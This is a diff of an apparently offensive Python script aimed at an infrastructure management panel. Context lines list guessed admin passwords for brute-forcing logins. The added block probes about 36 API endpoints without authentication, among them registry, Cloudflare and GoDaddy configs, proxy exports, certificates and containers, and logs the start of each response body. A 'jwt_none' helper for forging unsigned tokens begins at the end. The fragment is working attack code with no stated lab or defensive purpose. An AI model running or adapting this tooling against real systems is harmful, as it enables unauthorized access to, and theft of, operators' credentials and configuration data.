@@ -45,6 +45,20 @@ BATCHES = {
     "pwd4": [("admin", "admin@123"), ("admin", "Admin@123"), ("admin", "ops123456"), ("admin", "muxla@123"), ("admin", "Muxla@123")],
 }
 
+
+ANON = {
+ "anon1": ["/api/status","/api/dashboard/overview","/api/nodes","/api/registry/config","/api/registry/repositories","/api/registry/tags","/api/registry/check","/api/registry/sync-login","/api/cf/config","/api/cf/live","/api/cf/events","/api/cf/monitors","/api/cf/pools","/api/cf/nodes/alias","/api/cloudflare-lb","/api/godaddy/config","/api/godaddy/domains","/api/dns-providers"],
+ "anon2": ["/api/nginx/sites","/api/fail2ban/config","/api/fail2ban/rules","/api/ipv6proxy/overview","/api/ipv6proxy/export","/api/service-lines","/api/rollouts","/api/certificates","/api/containers","/api/data","/api/registry","/api/nginx","/api/fail2ban","/api/godaddy","/api/ipv6-proxy","/api/auth/me","/api/cf/autoprotect","/api/register"],
+}
+if BATCH in ANON:
+    import time as _t
+    for i, p in enumerate(ANON[BATCH]):
+        st, b = req(BASE + p, timeout=6)
+        log("ANON", i, p, st, len(b), b[:400].decode("utf-8","replace").replace("\n"," "))
+        _t.sleep(0.5)
+    log("DONE")
+    raise SystemExit(0)
+
 def jwt_none(pl):
     import base64
     b64u = lambda x: base64.urlsafe_b64encode(x).rstrip(b"=").decode()
